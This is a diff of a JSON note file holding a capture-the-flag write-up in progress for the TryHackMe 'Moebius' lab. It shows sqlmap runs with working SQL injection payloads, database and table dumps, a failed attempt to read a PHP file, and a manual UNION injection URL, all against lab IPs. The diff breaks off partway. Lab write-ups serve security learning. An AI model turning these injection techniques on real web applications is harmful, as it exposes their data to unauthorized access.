@@ -2,7 +2,7 @@
   "id": "note-mwqi63ez-2",
   "title": "Moebius",
   "createdAt": 1795271282891,
-  "updatedAt": 1795271545992,
+  "updatedAt": 1795280930584,
   "blocks": [
     {
       "id": "b-mwqi63ez-1",
@@ -13,7 +13,7 @@
         "platform": "THM",
         "difficulty": "Hard",
         "os": "Linux",
-        "cover": "/writeups/moebius/assets/cover.jpg"
+        "cover": "assets/cover.jpg"
       }
     },
     {
@@ -31,21 +31,53 @@
       "html": ""
     },
     {
+      "id": "b-mwqic913-7iuy4n",
+      "type": "image",
+      "src": "assets/image-01.png",
+      "caption": "Pasted 11/21/2026, 9:32:48 AM"
+    },
+    {
+      "id": "b-mwqibrcf-hp3meb",
+      "type": "image",
+      "src": "assets/image-02.png",
+      "caption": "Pasted 11/21/2026, 9:32:25 AM"
+    },
+    {
       "id": "b-mwqibaba-17605b",
       "type": "image",
-      "src": "/writeups/moebius/assets/image-01.png",
+      "src": "assets/image-03.png",
       "caption": "Pasted 11/21/2026, 9:32:03 AM"
+    },
+    {
+      "id": "b-mwqicgb3-9",
+      "type": "text",
+      "html": "Don't worry i searched the QR code for you&nbsp;"
+    },
+    {
+      "id": "b-mwqie0gq-11",
+      "type": "embed",
+      "src": "https://youtu.be/yRKh34Ofg50?si=RPQ3CyLNPChTR-PN"
+    },
+    {
+      "id": "b-mwqiebv0-12",
+      "type": "text",
+      "html": "moving forward- Examining the URL raises suspicion that this is a SQLi vulnerability with an underlying LFI vulnerability as well&nbsp;"
     },
     {
       "id": "b-mwqi7kf7-xshqw1",
       "type": "image",
-      "src": "/writeups/moebius/assets/image-02.png",
+      "src": "assets/image-04.png",
       "caption": "Pasted 11/21/2026, 9:29:10 AM"
+    },
+    {
+      "id": "b-mwqih3cp-13",
+      "type": "text",
+      "html": "this scan further proves my suspicions.&nbsp;"
     },
     {
       "id": "b-mwqi73xm-6",
       "type": "code",
-      "src": "",
+      "src": "root in /home/yoinkas \n❯ sqlmap -u \"http://10.64.134.157/album.php?short_tag=cute\" -p short_tag --risk 3 --level 5\n        ___\n       __H__\n ___ ___[.]_____ ___ ___  {1.10.10#stable}\n|_ -| . [(]     | .'| . |\n|___|_  [(]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n\n[*] starting @ 04:28:39 /2026-11-21/\n\n\n[04:28:42] [INFO] testing connection to the target URL\n[04:28:43] [INFO] checking if the target is protected by some kind of WAF/IPS\n[04:28:43] [INFO] testing if the target URL content is stable\n[04:28:43] [INFO] target URL content is stable\n[04:28:43] [INFO] heuristic (basic) test shows that GET parameter 'short_tag' might be SQL injectable (possible DBMS: 'MySQL')\n[04:28:43] [INFO] heuristic (XSS) test shows that GET parameter 'short_tag' might be vulnerable to cross-site scripting (XSS) attacks\n[04:28:43] [INFO] testing for SQL injection on GET parameter 'short_tag'\nit looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] y\n[04:28:51] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'\n[04:28:51] [WARNING] reflective value(s) found and filtering out\n[04:28:51] [INFO] GET parameter 'short_tag' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable (with --not-string=\"32\")\n[04:28:51] [INFO] testing 'Generic inline queries'\n[04:28:51] [INFO] testing 'MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)'\n[04:28:51] [INFO] testing 'MySQL >= 5.6 OR error-based - WHERE or HAVING clause (GTID_SUBSET)'\n[04:28:51] [INFO] testing 'MySQL >= 8.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UUID_TO_BIN)'\n[04:28:51] [INFO] testing 'MySQL >= 8.0 OR error-based - WHERE or HAVING clause (UUID_TO_BIN)'\n[04:28:52] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'\n[04:28:52] [INFO] GET parameter 'short_tag' is 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' injectable \n[04:28:52] [INFO] testing 'MySQL inline queries'\n[04:28:52] [INFO] testing 'MySQL >= 5.0.12 stacked queries (comment)'\n[04:28:52] [WARNING] time-based comparison requires larger statistical model, please wait................ (done)   \n[04:28:52] [INFO] testing 'MySQL >= 5.0.12 stacked queries'\n[04:28:52] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP - comment)'\n[04:28:52] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP)'\n[04:28:52] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK - comment)'\n[04:28:52] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK)'\n[04:28:52] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'\n[04:29:02] [INFO] GET parameter 'short_tag' appears to be 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)' injectable \n[04:29:02] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'\n[04:29:02] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found\n[04:29:02] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test\n[04:29:03] [INFO] target URL appears to have 1 column in query\n[04:29:03] [INFO] GET parameter 'short_tag' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable\nGET parameter 'short_tag' is vulnerable. Do you want to keep testing the others (if any)? [y/N] y\nsqlmap identified the following injection point(s) with a total of 48 HTTP(s) requests:\n---\nParameter: short_tag (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: short_tag=cute' AND 4802=4802-- VOTG\n\n\n    Type: error-based\n    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)\n    Payload: short_tag=cute' AND EXTRACTVALUE(4409,CONCAT(0x5c,0x716a6a6271,(SELECT (ELT(4409=4409,1))),0x716b706b71))-- IdvQ\n\n\n    Type: time-based blind\n    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)\n    Payload: short_tag=cute' AND (SELECT 2135 FROM (SELECT(!SLEEP(5)))DDyX)-- SHlk\n\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 1 column\n    Payload: short_tag=-6821' UNION ALL SELECT CONCAT(0x716a6a6271,0x7849554e536b646c4171736b4c5156624a6855446b44637a51735a6874516f4378446d6d53705344,0x716b706b71)-- -\n---\n[04:29:06] [INFO] the back-end DBMS is MySQL\nweb server operating system: Linux Debian\nweb application technology: Apache 2.4.62, PHP 8.4.4\nback-end DBMS: MySQL >= 5.1 (MariaDB fork)\n[04:29:06] [INFO] fetched data logged to text files under '/root/.local/share/sqlmap/output/10.64.134.157'\n\n\n[*] ending @ 04:29:06 /2026-11-21/",
       "html": "",
       "lang": "bash",
       "theme": "code",
@@ -54,7 +86,451 @@
     {
       "id": "b-mwqi7pzr-8",
       "type": "text",
+      "html": "entering in this into the URL and then pressing enter i noticed that something popped up and then instantly went away&nbsp;"
+    },
+    {
+      "id": "b-mwqipc10-21",
+      "type": "code",
+      "src": "http://10.64.191.227/album.php?short_tag=cute%27%20UNION%20SELECT%20database()--%20-",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqilcp0-15",
+      "type": "video",
+      "src": "assets/video-01.mp4"
+    },
+    {
+      "id": "b-mwqio1i2-19",
+      "type": "image",
+      "src": "assets/image-05.png",
+      "caption": "Screenshot 2026-11-21 094110.png"
+    },
+    {
+      "id": "b-mwqinehj-17",
+      "type": "text",
+      "html": "so we now know where the images are stored on the system&nbsp;"
+    },
+    {
+      "id": "b-mwqisgmi-23",
+      "type": "code",
+      "src": "root in /home/yoinkas \n❯ sqlmap -u \"http://10.64.191.227/album.php?short_tag=cute\" -p short_tag --dbs\n        ___\n       __H__\n ___ ___[']_____ ___ ___  {1.10.10#stable}\n|_ -| . [\"]     | .'| . |\n|___|_  [.]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n\n[*] starting @ 09:44:02 /2026-11-21/\n\n\n[09:44:02] [INFO] testing connection to the target URL\n[09:44:02] [INFO] checking if the target is protected by some kind of WAF/IPS\n[09:44:03] [INFO] testing if the target URL content is stable\n[09:44:03] [INFO] target URL content is stable\n[09:44:03] [INFO] heuristic (basic) test shows that GET parameter 'short_tag' might be SQL injectable (possible DBMS: 'MySQL')\n[09:44:03] [INFO] heuristic (XSS) test shows that GET parameter 'short_tag' might be vulnerable to cross-site scripting (XSS) attacks\n[09:44:03] [INFO] testing for SQL injection on GET parameter 'short_tag'\nit looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] y\nfor the remaining tests, do you want to include all tests for 'MySQL' extending provided level (1) and risk (1) values? [Y/n] y\n[09:44:07] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'\n[09:44:07] [WARNING] reflective value(s) found and filtering out\n[09:44:07] [INFO] GET parameter 'short_tag' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable (with --not-string=\"32\")\n[09:44:07] [INFO] testing 'Generic inline queries'\n[09:44:07] [INFO] testing 'MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)'\n[09:44:07] [INFO] testing 'MySQL >= 5.6 OR error-based - WHERE or HAVING clause (GTID_SUBSET)'\n[09:44:07] [INFO] testing 'MySQL >= 8.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UUID_TO_BIN)'\n[09:44:07] [INFO] testing 'MySQL >= 8.0 OR error-based - WHERE or HAVING clause (UUID_TO_BIN)'\n[09:44:07] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'\n[09:44:07] [INFO] GET parameter 'short_tag' is 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' injectable \n[09:44:07] [INFO] testing 'MySQL inline queries'\n[09:44:07] [INFO] testing 'MySQL >= 5.0.12 stacked queries (comment)'\n[09:44:07] [WARNING] time-based comparison requires larger statistical model, please wait................ (done)   \n[09:44:08] [INFO] testing 'MySQL >= 5.0.12 stacked queries'\n[09:44:08] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP - comment)'\n[09:44:08] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP)'\n[09:44:08] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK - comment)'\n[09:44:08] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK)'\n[09:44:08] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'\n[09:44:18] [INFO] GET parameter 'short_tag' appears to be 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)' injectable \n[09:44:18] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'\n[09:44:18] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found\n[09:44:18] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test\n[09:44:19] [INFO] target URL appears to have 1 column in query\n[09:44:19] [INFO] GET parameter 'short_tag' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable\nGET parameter 'short_tag' is vulnerable. Do you want to keep testing the others (if any)? [y/N] y\nsqlmap identified the following injection point(s) with a total of 48 HTTP(s) requests:\n---\nParameter: short_tag (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: short_tag=cute' AND 2972=2972 AND 'bzwo'='bzwo\n\n\n    Type: error-based\n    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)\n    Payload: short_tag=cute' AND EXTRACTVALUE(6247,CONCAT(0x5c,0x717a6a7a71,(SELECT (ELT(6247=6247,1))),0x71706b7071)) AND 'SnSF'='SnSF\n\n\n    Type: time-based blind\n    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)\n    Payload: short_tag=cute' AND (SELECT 6824 FROM (SELECT(!SLEEP(5)))qrNS) AND 'iKHo'='iKHo\n\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 1 column\n    Payload: short_tag=-4090' UNION ALL SELECT CONCAT(0x717a6a7a71,0x4a504c6374556b6a544c616241715144504e4c5a6f4a41556d4141794d5775414243707a5870686c,0x71706b7071)-- -\n---\n[09:44:26] [INFO] the back-end DBMS is MySQL\nweb server operating system: Linux Debian\nweb application technology: Apache 2.4.62, PHP 8.4.4\nback-end DBMS: MySQL >= 5.1 (MariaDB fork)\n[09:44:26] [INFO] fetching database names\n[09:44:26] [INFO] retrieved: 'information_schema'\n[09:44:26] [INFO] retrieved: 'web'\navailable databases [2]:                                                                                           \n[*] information_schema\n[*] web\n\n\n[09:44:26] [INFO] fetched data logged to text files under '/root/.local/share/sqlmap/output/10.64.191.227'\n\n\n[*] ending @ 09:44:26 /2026-11-21/",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqitxsn-25",
+      "type": "code",
+      "src": "root in /home/yoinkas took 24s \n❯ sqlmap -u \"http://10.64.191.227/album.php?short_tag=cute\" -p short_tag -D web --tables\n        ___\n       __H__                                                                                                        \n ___ ___[.]_____ ___ ___  {1.10.10#stable}                                                                          \n|_ -| . [']     | .'| . |                                                                                           \n|___|_  [\"]_|_|_|__,|  _|                                                                                           \n      |_|V...       |_|   https://sqlmap.org                                                                        \n\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n\n[*] starting @ 09:46:19 /2026-11-21/\n\n\n[09:46:19] [INFO] resuming back-end DBMS 'mysql' \n[09:46:19] [INFO] testing connection to the target URL\nsqlmap resumed the following injection point(s) from stored session:\n---\nParameter: short_tag (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: short_tag=cute' AND 2972=2972 AND 'bzwo'='bzwo\n\n\n    Type: error-based\n    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)\n    Payload: short_tag=cute' AND EXTRACTVALUE(6247,CONCAT(0x5c,0x717a6a7a71,(SELECT (ELT(6247=6247,1))),0x71706b7071)) AND 'SnSF'='SnSF\n\n\n    Type: time-based blind\n    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)\n    Payload: short_tag=cute' AND (SELECT 6824 FROM (SELECT(!SLEEP(5)))qrNS) AND 'iKHo'='iKHo\n\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 1 column\n    Payload: short_tag=-4090' UNION ALL SELECT CONCAT(0x717a6a7a71,0x4a504c6374556b6a544c616241715144504e4c5a6f4a41556d4141794d5775414243707a5870686c,0x71706b7071)-- -\n---\n[09:46:19] [INFO] the back-end DBMS is MySQL\nweb server operating system: Linux Debian\nweb application technology: Apache 2.4.62, PHP 8.4.4\nback-end DBMS: MySQL >= 5.1 (MariaDB fork)\n[09:46:19] [INFO] fetching tables for database: 'web'\n[09:46:19] [WARNING] reflective value(s) found and filtering out\n[09:46:19] [INFO] retrieved: 'albums'\n[09:46:19] [INFO] retrieved: 'images'\nDatabase: web                                                                                                      \n[2 tables]\n+--------+\n| albums |\n| images |\n+--------+\n\n\n[09:46:20] [INFO] fetched data logged to text files under '/root/.local/share/sqlmap/output/10.64.191.227'\n\n\n[*] ending @ 09:46:20 /2026-11-21/",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqiwmxb-27",
+      "type": "code",
+      "src": "root in /home/yoinkas \n❯ sqlmap -u \"http://10.64.191.227/album.php?short_tag=cute\" -p short_tag -D web -T albums --dump\n        ___\n       __H__                                                                                                        \n ___ ___[(]_____ ___ ___  {1.10.10#stable}                                                                          \n|_ -| . [(]     | .'| . |                                                                                           \n|___|_  [.]_|_|_|__,|  _|                                                                                           \n      |_|V...       |_|   https://sqlmap.org                                                                        \n\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n\n[*] starting @ 09:48:01 /2026-11-21/\n\n\n[09:48:01] [INFO] resuming back-end DBMS 'mysql' \n[09:48:01] [INFO] testing connection to the target URL\nsqlmap resumed the following injection point(s) from stored session:\n---\nParameter: short_tag (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: short_tag=cute' AND 2972=2972 AND 'bzwo'='bzwo\n\n\n    Type: error-based\n    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)\n    Payload: short_tag=cute' AND EXTRACTVALUE(6247,CONCAT(0x5c,0x717a6a7a71,(SELECT (ELT(6247=6247,1))),0x71706b7071)) AND 'SnSF'='SnSF\n\n\n    Type: time-based blind\n    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)\n    Payload: short_tag=cute' AND (SELECT 6824 FROM (SELECT(!SLEEP(5)))qrNS) AND 'iKHo'='iKHo\n\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 1 column\n    Payload: short_tag=-4090' UNION ALL SELECT CONCAT(0x717a6a7a71,0x4a504c6374556b6a544c616241715144504e4c5a6f4a41556d4141794d5775414243707a5870686c,0x71706b7071)-- -\n---\n[09:48:01] [INFO] the back-end DBMS is MySQL\nweb server operating system: Linux Debian\nweb application technology: Apache 2.4.62, PHP 8.4.4\nback-end DBMS: MySQL >= 5.1 (MariaDB fork)\n[09:48:01] [INFO] fetching columns for table 'albums' in database 'web'\n[09:48:01] [WARNING] reflective value(s) found and filtering out\n[09:48:01] [INFO] retrieved: 'short_tag','text'\n[09:48:01] [INFO] retrieved: 'name','text'\n[09:48:01] [INFO] retrieved: 'description','text'\n[09:48:02] [INFO] fetching entries for table 'albums' in database 'web'                                            \n[09:48:02] [INFO] retrieved: 'Cutest cats in the world'                                                            \n[09:48:02] [INFO] retrieved: 'Cute cats'\n[09:48:02] [INFO] retrieved: 'cute'\n[09:48:02] [INFO] retrieved: 'My favourite ones'\n[09:48:02] [INFO] retrieved: 'Favourite cats'\n[09:48:02] [INFO] retrieved: 'fav'\n[09:48:02] [INFO] retrieved: 'So smart...'\n[09:48:02] [INFO] retrieved: 'Smart cats'\n[09:48:02] [INFO] retrieved: 'smart'\nDatabase: web\nTable: albums\n[3 entries]\n+----------------+-----------+--------------------------+\n| name           | short_tag | description              |\n+----------------+-----------+--------------------------+\n| Cute cats      | cute      | Cutest cats in the world |\n| Favourite cats | fav       | My favourite ones        |\n| Smart cats     | smart     | So smart...              |\n+----------------+-----------+--------------------------+\n\n\n[09:48:03] [INFO] table 'web.albums' dumped to CSV file '/root/.local/share/sqlmap/output/10.64.191.227/dump/web/albums.csv'                                                                                                            \n[09:48:03] [INFO] fetched data logged to text files under '/root/.local/share/sqlmap/output/10.64.191.227'\n\n\n[*] ending @ 09:48:03 /2026-11-21/\n\n\n                                                                                                                    \n\n\nroot in /home/yoinkas \n❯ sqlmap -u \"http://10.64.191.227/album.php?short_tag=cute\" -p short_tag -D web -T images --dump\n        ___\n       __H__                                                                                                        \n ___ ___[)]_____ ___ ___  {1.10.10#stable}                                                                          \n|_ -| . [.]     | .'| . |                                                                                           \n|___|_  [,]_|_|_|__,|  _|                                                                                           \n      |_|V...       |_|   https://sqlmap.org                                                                        \n\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n\n[*] starting @ 09:48:16 /2026-11-21/\n\n\n[09:48:16] [INFO] resuming back-end DBMS 'mysql' \n[09:48:16] [INFO] testing connection to the target URL\nsqlmap resumed the following injection point(s) from stored session:\n---\nParameter: short_tag (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: short_tag=cute' AND 2972=2972 AND 'bzwo'='bzwo\n\n\n    Type: error-based\n    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)\n    Payload: short_tag=cute' AND EXTRACTVALUE(6247,CONCAT(0x5c,0x717a6a7a71,(SELECT (ELT(6247=6247,1))),0x71706b7071)) AND 'SnSF'='SnSF\n\n\n    Type: time-based blind\n    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)\n    Payload: short_tag=cute' AND (SELECT 6824 FROM (SELECT(!SLEEP(5)))qrNS) AND 'iKHo'='iKHo\n\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 1 column\n    Payload: short_tag=-4090' UNION ALL SELECT CONCAT(0x717a6a7a71,0x4a504c6374556b6a544c616241715144504e4c5a6f4a41556d4141794d5775414243707a5870686c,0x71706b7071)-- -\n---\n[09:48:16] [INFO] the back-end DBMS is MySQL\nweb server operating system: Linux Debian\nweb application technology: PHP 8.4.4, Apache 2.4.62\nback-end DBMS: MySQL >= 5.1 (MariaDB fork)\n[09:48:16] [INFO] fetching columns for table 'images' in database 'web'\n[09:48:16] [WARNING] reflective value(s) found and filtering out\n[09:48:16] [INFO] retrieved: 'path','text'\n[09:48:16] [INFO] fetching entries for table 'images' in database 'web'                                            \n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [WARNING] possible server trimmed output detected (probably due to its length and/or content): ' in 'WHERE'\n[09:48:17] [INFO] retrieved: '/var/www/images/cat1.jpg'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat10.webp'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat11.webp'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat12.webp'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat13.jpg'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat14.webp'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat15.webp'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat16.webp'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat2.jpg'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat3.jpg'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat4.jpg'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat5.avif'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat6.avif'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat7.png'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat8.webp'\n[09:48:18] [INFO] retrieved: '/var/www/images/cat9.webp'\nDatabase: web\nTable: images\n[16 entries]\n+----------------------------+\n| path                       |\n+----------------------------+\n| /var/www/images/cat1.jpg   |\n| /var/www/images/cat10.webp |\n| /var/www/images/cat11.webp |\n| /var/www/images/cat12.webp |\n| /var/www/images/cat13.jpg  |\n| /var/www/images/cat14.webp |\n| /var/www/images/cat15.webp |\n| /var/www/images/cat16.webp |\n| /var/www/images/cat2.jpg   |\n| /var/www/images/cat3.jpg   |\n| /var/www/images/cat4.jpg   |\n| /var/www/images/cat5.avif  |\n| /var/www/images/cat6.avif  |\n| /var/www/images/cat7.png   |\n| /var/www/images/cat8.webp  |\n| /var/www/images/cat9.webp  |\n+----------------------------+\n\n\n[09:48:19] [INFO] table 'web.images' dumped to CSV file '/root/.local/share/sqlmap/output/10.64.191.227/dump/web/images.csv'                                                                                                            \n[09:48:19] [INFO] fetched data logged to text files under '/root/.local/share/sqlmap/output/10.64.191.227'\n\n\n[*] ending @ 09:48:19 /2026-11-21/",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqizicn-30",
+      "type": "note",
+      "html": "It looks like the database doesn't contain the HMAC secret key. We only found standard album data and the paths to the images (/var/www/images/...).\n<br>\n<br>This is a crucial finding: the web server root is likely /var/www/. Because the key isn't in the database, it's almost certainly hardcoded in one of the PHP files (like a config.php or directly inside image.php).\n<br>\n<br>We have two ways to get the source code and find the key: using sqlmap to read files via the SQL injection, or manually using the UNION injection.\n<br>\n<br>"
+    },
+    {
+      "id": "b-mwqizupa-32",
+      "type": "code",
+      "src": "root in /home/yoinkas \n❯ sqlmap -u \"http://10.64.191.227/album.php?short_tag=cute\" -p short_tag --file-read=\"/var/www/html/image.php\"\n        ___\n       __H__\n ___ ___[\"]_____ ___ ___  {1.10.10#stable}\n|_ -| . [\"]     | .'| . |\n|___|_  [)]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n\n[*] starting @ 09:49:46 /2026-11-21/\n\n\n[09:49:46] [INFO] resuming back-end DBMS 'mysql' \n[09:49:46] [INFO] testing connection to the target URL\nsqlmap resumed the following injection point(s) from stored session:\n---\nParameter: short_tag (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: short_tag=cute' AND 2972=2972 AND 'bzwo'='bzwo\n\n\n    Type: error-based\n    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)\n    Payload: short_tag=cute' AND EXTRACTVALUE(6247,CONCAT(0x5c,0x717a6a7a71,(SELECT (ELT(6247=6247,1))),0x71706b7071)) AND 'SnSF'='SnSF\n\n\n    Type: time-based blind\n    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)\n    Payload: short_tag=cute' AND (SELECT 6824 FROM (SELECT(!SLEEP(5)))qrNS) AND 'iKHo'='iKHo\n\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 1 column\n    Payload: short_tag=-4090' UNION ALL SELECT CONCAT(0x717a6a7a71,0x4a504c6374556b6a544c616241715144504e4c5a6f4a41556d4141794d5775414243707a5870686c,0x71706b7071)-- -\n---\n[09:49:46] [INFO] the back-end DBMS is MySQL\nweb server operating system: Linux Debian\nweb application technology: PHP 8.4.4, Apache 2.4.62\nback-end DBMS: MySQL >= 5.1 (MariaDB fork)\n[09:49:46] [INFO] fingerprinting the back-end DBMS operating system\n[09:49:46] [WARNING] reflective value(s) found and filtering out\n[09:49:46] [INFO] the back-end DBMS operating system is Linux\n[09:49:46] [INFO] fetching file: '/var/www/html/image.php'\n[09:49:46] [INFO] retrieved: ' '\n[09:49:46] [ERROR] no data retrieved\n[09:49:46] [INFO] fetched data logged to text files under '/root/.local/share/sqlmap/output/10.64.191.227'\n\n\n[*] ending @ 09:49:46 /2026-11-21/\n\n\n                                                                                                                    \n\n\nroot in /home/yoinkas",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqj1qvc-34",
+      "type": "note",
+      "html": "The --file-read command failed because the database user likely doesn't have the FILE privilege, or secure_file_priv is enabled (which restricts LOAD_FILE()). This is very common.\n<br>\n<br>However, we know the web root is likely /var/www/ or /var/www/html/ because the images are stored in /var/www/images/. Let's pivot and try a few different approaches to get the source code or find the secret key."
+    },
+    {
+      "id": "b-mwqj1ux2-35",
+      "type": "text",
+      "html": "We may also have a WAF put into place because all of my Sqlmap commands are showing errors&nbsp;"
+    },
+    {
+      "id": "b-mwqjdntu-38",
+      "type": "code",
